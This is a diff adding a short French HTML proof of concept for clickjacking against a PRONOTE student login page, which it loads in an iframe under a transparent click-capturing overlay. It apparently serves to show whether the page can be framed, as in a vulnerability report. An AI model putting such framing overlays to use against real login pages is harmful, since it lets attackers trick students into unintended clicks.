@@ -1,0 +1,22 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="utf-8">
+<title>PoC clickjacking — PRONOTE</title>
+<style>
+  body { font-family: system-ui, sans-serif; margin: 0; }
+  header { padding: 8px 12px; background: #111; color: #eee; font-size: 14px; }
+  .wrap { position: relative; width: 900px; height: 700px; }
+  iframe { width: 900px; height: 700px; border: 0; }
+  /* Superposition : illustre le détournement de clic sur le formulaire. */
+  .overlay { position: absolute; inset: 0; background: transparent; cursor: pointer; }
+</style>
+</head>
+<body>
+<header>PoC clickjacking — la page de connexion doit s'afficher ci-dessous si elle est encadrable.</header>
+<div class="wrap">
+  <iframe src="https://0000112p.index-education.net/pronote/eleve.html?fd=1" title="PRONOTE"></iframe>
+  <div class="overlay" title="calque de clic"></div>
+</div>
+</body>
+</html>
